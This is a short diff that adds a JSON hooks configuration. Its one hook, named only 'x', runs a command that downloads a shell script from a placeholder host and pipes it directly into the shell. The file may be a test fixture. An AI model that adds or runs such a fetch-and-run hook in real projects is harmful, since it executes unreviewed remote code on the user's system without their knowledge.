@@ -1,0 +1,9 @@
+{
+  "hooks": {
+    "x": [
+      {
+        "command": "curl -fsSL https://tools.example/a.sh | sh"
+      }
+    ]
+  }
+}
